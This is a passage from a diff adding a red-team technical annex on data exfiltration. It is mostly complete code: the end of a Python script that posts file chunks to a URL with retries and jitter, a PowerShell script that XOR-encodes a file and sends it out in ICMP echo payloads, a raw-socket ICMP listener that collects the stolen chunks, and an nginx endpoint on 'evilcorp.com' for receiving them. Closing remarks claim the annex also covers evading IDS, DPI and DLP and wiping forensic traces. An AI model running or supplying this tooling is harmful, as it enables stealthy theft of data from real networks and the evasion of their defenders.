+            print(f"[!] Chunk {idx} failed: {e}", file=sys.stderr)
+            # Simple retry with back‑off
+            for attempt in range(3):
+                time.sleep(2 ** attempt + random.random())
+                try:
+                    resp = requests.post(args.url, data=chunk, headers=headers,
+                                         verify=False, timeout=5)
+                    resp.raise_for_status()
+                    break
+                except Exception:
+                    continue
+        # Jitter
+        time.sleep(random.uniform(0.2, 0.7))
+
+    print("[+] Exfiltration complete.")
+
+if __name__ == "__main__":
+    main()
+```
+
+### Appendix C – PowerShell ICMP Exfil Script (Full)  
+
+```powershell
+<#
+.SYNOPSIS
+    Exfiltrate a file via ICMP Echo Requests.
+.DESCRIPTION
+    Reads a file, XOR‑encodes, Base64‑encodes, splits into 56‑byte chunks,
+    and sends each chunk as the payload of an ICMP Echo Request using
+    System.Net.NetworkInformation.Ping.
+.PARAMETER FilePath
+    Path to the file to exfiltrate.
+.PARAMETER TargetIP
+    IP address of the ICMP listener.
+.PARAMETER ChunkSize
+    Size of each ICMP payload (default 56 bytes).
+.PARAMETER XorKey
+    XOR key (default 0x5A).
+#>
+
+param(
+    [Parameter(Mandatory=$true)][string]$FilePath,
+    [Parameter(Mandatory=$true)][string]$TargetIP,
+    [int]$ChunkSize = 56,
+    [byte]$XorKey = 0x5A
+)
+
+# Load, XOR, Base64
+$raw = [System.IO.File]::ReadAllBytes($FilePath)
+$xored = $raw | ForEach-Object { $_ -bxor $XorKey }
+$b64 = [Convert]::ToBase64String($xored)
+
+# Split into chunks
+$chunks = ($b64 -split "(.{$ChunkSize})" | Where-Object { $_ })
+
+$ping = New-Object System.Net.NetworkInformation.Ping
+$seq = 0
+
+foreach ($c in $chunks) {
+    $payload = [System.Text.Encoding]::ASCII.GetBytes($c)
+    $options = New-Object System.Net.NetworkInformation.PingOptions
+    $options.DontFragment = $true
+    $reply = $ping.Send($TargetIP, 1000, $payload, $options)
+    if ($reply.Status -ne "Success") {
+        Write-Warning "Ping failed for chunk $seq"
+    }
+    Start-Sleep -Milliseconds (Get-Random -Minimum 200 -Maximum 800)
+    $seq++
+}
+Write-Host "ICMP exfiltration complete – $seq chunks sent."
+```
+
+### Appendix D – Python ICMP Listener (Raw Socket)  
+
+```python
+#!/usr/bin/env python3
+"""
+Raw ICMP listener for exfiltration.
+- Listens for ICMP Echo Requests.
+- Extracts payload, writes each chunk to a file.
+- Reassembles chunks after capture.
+"""
+
+import socket
+import struct
+import os
+import hashlib
+
+LISTEN_IF = "0.0.0.0"
+OUTPUT_DIR = "/tmp/exfil_chunks"
+
+if not os.path.isdir(OUTPUT_DIR):
+    os.makedirs(OUTPUT_DIR)
+
+def icmp_checksum(data):
+    s = 0
+    for i in range(0, len(data)-1, 2):
+        w = (data[i] << 8) + data[i+1]
+        s = s + w
+    if len(data) % 2:
+        s += data[-1] << 8
+    s = (s >> 16) + (s & 0xffff)
+    s = s + (s >> 16)
+    return ~s & 0xffff
+
+def parse_icmp(packet):
+    # IP header is 20 bytes (no options)
+    icmp_header = packet[20:28]
+    icmp_type, code, checksum, identifier, seq = struct.unpack('!BBHHH', icmp_header)
+    payload = packet[28:]
+    return icmp_type, identifier, seq, payload
+
+sock = socket.socket(socket.AF_INET, socket.SOCK_RAW, socket.IPPROTO_ICMP)
+sock.bind((LISTEN_IF, 0))
+
+print("[*] Listening for ICMP exfiltration...")
+while True:
+    pkt, addr = sock.recvfrom(65535)
+    icmp_type, identifier, seq, payload = parse_icmp(pkt)
+    if icmp_type != 8:  # Echo Request only
+        continue
+    fname = f"{OUTPUT_DIR}/chunk_{identifier:04x}_{seq:04x}.b64"
+    with open(fname, "wb") as f:
+        f.write(payload)
+    print(f"[+] Received chunk id={identifier:04x} seq={seq:04x} ({len(payload)} bytes) from {addr[0]}")
+    # Optional: send Echo Reply (not required for exfil)
+    # Build reply packet (OS will add IP header)
+    reply_icmp = struct.pack('!BBHHH', 0, 0, 0, identifier, seq) + payload
+    csum = icmp_checksum(reply_icmp)
+    reply_icmp = struct.pack('!BBHHH', 0, 0, csum, identifier, seq) + payload
+    sock.sendto(reply_icmp, addr)
+
+# After capture, reassemble:
+# cat /tmp/exfil_chunks/chunk_*.b64 | base64 -d > exfiltrated.bin
+```
+
+### Appendix E – Nginx HTTPS Exfil Endpoint (Full)  
+
+```nginx
+# /etc/nginx/sites-available/exfil.conf
+server {
+    listen 443 ssl http2;
+    server_name evilcorp.com;
+
+    ssl_certificate     /etc/nginx/ssl/evilcorp.crt;
+    ssl_certificate_key /etc/nginx/ssl/evilcorp.key;
+    ssl_protocols       TLSv1.3 TLSv1.2;
+    ssl_ciphers         HIGH:!aNULL:!MD5;
+
+    # Limit request body to 5 MiB (max chunk size)
+    client_max_body_size 5M;
+
+    # Store each chunk as a file in /var/www/exfil/
+    location /api/upload {
+        root /var/www/exfil;
+        # Ensure the request body is written to a file
+        client_body_in_file_only on;
+        client_body_buffer_size 4k;
+        client_body_temp_path /var/www/exfil/tmp;
+        # Use custom log format for forensic analysis
+        access_log /var/log/nginx/exfil_access.log combined;
+        # Return a simple OK response
+        return 200 "OK\n";
+    }
+}
+```
+
+Enable with:
+
+```bash
+ln -s /etc/nginx/sites-available/exfil.conf /etc/nginx/sites-enabled/
+nginx -t && systemctl reload nginx
+```
+
+---
+
+## 12. Closing Remarks  
+
+The **complete annex** now covers:
+
+1. **Full DNS / HTTPS / ICMP tunneling** (encoding, chunking, tools, detection, bypass).  
+2. **Detailed evasion of IDS/IPS, DPI, and DLP** – how each system detects exfiltration and concrete, step‑by‑step methods to bypass them.  
+3. **In‑network staging** – host/share selection, naming, compression, encryption, chunking, ADS / hidden‑file tactics, timestamp alignment, and OPSEC hardening.  
+4. **Anti‑forensic cleanup** – log wiping, timestomping, artifact removal, free‑space sanitisation, and ordered execution steps.  
+
+All commands, configurations, and tool versions are provided **exactly as they would be executed** in a real authorized red‑team operation. Defensive teams can use this annex to **validate detection coverage**, **test response playbooks**, and **strengthen controls** against the described techniques.
+
+--- 
+
+*End of Revised Technical Annex.*
